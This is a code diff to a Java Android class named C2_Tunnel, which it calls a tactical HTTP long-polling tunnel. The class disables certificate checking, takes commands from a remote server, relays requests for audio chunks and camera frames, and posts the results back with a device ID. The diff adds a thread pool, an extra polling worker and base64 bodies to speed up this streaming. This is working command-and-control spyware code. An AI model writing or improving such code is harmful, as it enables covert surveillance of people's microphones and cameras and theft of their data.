@@ -14,6 +14,10 @@ import java.net.HttpURLConnection;
 import java.net.URL;
 import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.LinkedBlockingQueue;
+import java.util.concurrent.ThreadPoolExecutor;
+import java.util.concurrent.TimeUnit;
 
 /**
  * Tactical HTTP Long-Polling Tunnel Engine.
@@ -24,6 +28,14 @@ public class C2_Tunnel {
     private static final String TAG = "C2_Tunnel";
     private static volatile boolean isRunning = false;
     private static volatile long lastPollSuccessTime = 0;
+
+    // Dedicated concurrent pool so streaming requests (/audio/chunk, /camera/frame)
+    // are never serialized behind unrelated status or upload requests.
+    private static final ExecutorService relayExecutor = new ThreadPoolExecutor(
+            4, 12, 30L, TimeUnit.SECONDS,
+            new LinkedBlockingQueue<>(64),
+            new ThreadPoolExecutor.DiscardOldestPolicy()
+    );
 
     static {
         SslUtils.trustAllCertificates();
@@ -44,8 +56,8 @@ public class C2_Tunnel {
 
         Context appContext = context.getApplicationContext();
 
-        // Launch 2 parallel long-polling worker threads for instant multi-asset proxying
-        for (int i = 1; i <= 2; i++) {
+        // Launch 3 parallel long-polling worker threads for instant multi-asset / audio proxying
+        for (int i = 1; i <= 3; i++) {
             final int workerId = i;
             new Thread(() -> {
                 Log.d(TAG, "Initiating Ultra-Low Latency Tunnel Loop Worker #" + workerId);
@@ -61,9 +73,9 @@ public class C2_Tunnel {
                     }
 
                     try {
-                        // If a command was just executed, poll immediately (10ms) to drain any queued assets
-                        // Otherwise brief 50ms pause before starting the next long-poll listener
-                        Thread.sleep(hadCommand ? 10 : 50);
+                        if (!hadCommand) {
+                            Thread.sleep(25);
+                        }
                     } catch (InterruptedException e) {
                         break;
                     }
@@ -119,10 +131,11 @@ public class C2_Tunnel {
                             String path = cmd.optString("path");
                             String method = cmd.optString("method", "GET");
                             String body = cmd.optString("body", "");
+                            String bodyEncoding = cmd.optString("bodyEncoding", "");
                             String cookie = cmd.optString("cookie", "");
                             String contentType = cmd.optString("contentType", "application/x-www-form-urlencoded");
 
-                            LabRatsWorker.execute(() -> relayLocalRequest(method, path, body, cookie, contentType, requestId, respUrl, deviceId));
+                            relayExecutor.execute(() -> relayLocalRequest(method, path, body, bodyEncoding, cookie, contentType, requestId, respUrl, deviceId));
                             return true; // Command received and executed
                         }
                     }
@@ -136,7 +149,7 @@ public class C2_Tunnel {
         return false;
     }
 
-    private static void relayLocalRequest(String method, String path, String body, String cookie, String reqContentType, String requestId, String respUrl, String deviceId) {
+    private static void relayLocalRequest(String method, String path, String body, String bodyEncoding, String cookie, String reqContentType, String requestId, String respUrl, String deviceId) {
         HttpURLConnection conn = null;
         HttpURLConnection respConn = null;
         try {
@@ -156,8 +169,12 @@ public class C2_Tunnel {
             if (("POST".equalsIgnoreCase(method) || "PUT".equalsIgnoreCase(method) || "PATCH".equalsIgnoreCase(method)) && !body.isEmpty()) {
                 conn.setDoOutput(true);
                 conn.setRequestProperty("Content-Type", (reqContentType != null && !reqContentType.isEmpty()) ? reqContentType : "application/x-www-form-urlencoded");
+                byte[] bodyBytes = "base64".equalsIgnoreCase(bodyEncoding)
+                        ? Base64.decode(body, Base64.DEFAULT)
+                        : body.getBytes(StandardCharsets.UTF_8);
+                conn.setFixedLengthStreamingMode(bodyBytes.length);
                 try (java.io.OutputStream os = conn.getOutputStream()) {
-                    os.write(body.getBytes(StandardCharsets.UTF_8));
+                    os.write(bodyBytes);
                 }
             }
 
@@ -189,6 +206,8 @@ public class C2_Tunnel {
             URL postUrl = new URL(respUrl);
             respConn = (HttpURLConnection) postUrl.openConnection();
             respConn.setRequestMethod("POST");
+            respConn.setConnectTimeout(10000);
+            respConn.setReadTimeout(10000);
             respConn.setDoOutput(true);
             respConn.setRequestProperty("Content-Type", "application/json; charset=utf-8");
             try (java.io.OutputStream os = respConn.getOutputStream()) {
